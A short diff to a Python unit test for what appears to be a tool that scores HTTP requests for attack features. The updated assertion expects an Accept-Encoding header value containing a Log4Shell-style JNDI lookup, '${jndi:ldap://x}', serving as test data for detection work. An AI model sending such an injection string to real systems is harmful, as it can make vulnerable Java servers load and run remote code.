@@ -168,7 +168,7 @@ class ScoreRequestsTest(unittest.TestCase):
         best, top, attack = tm.score_requests(self.Length(), mf.transform, [req])
         self.assertLess(best["A"][0], best["C"][0])  # A and B do not score Accept-Encoding
         self.assertEqual(best["A"][0], best["B"][0])
-        self.assertEqual(top["C"][0], ("header", 1))
+        self.assertEqual(top["C"][0], ("header", 1, "gzip, deflate, br${jndi:ldap://x}"))
         self.assertEqual(len(attack[0]), 1)
 
 
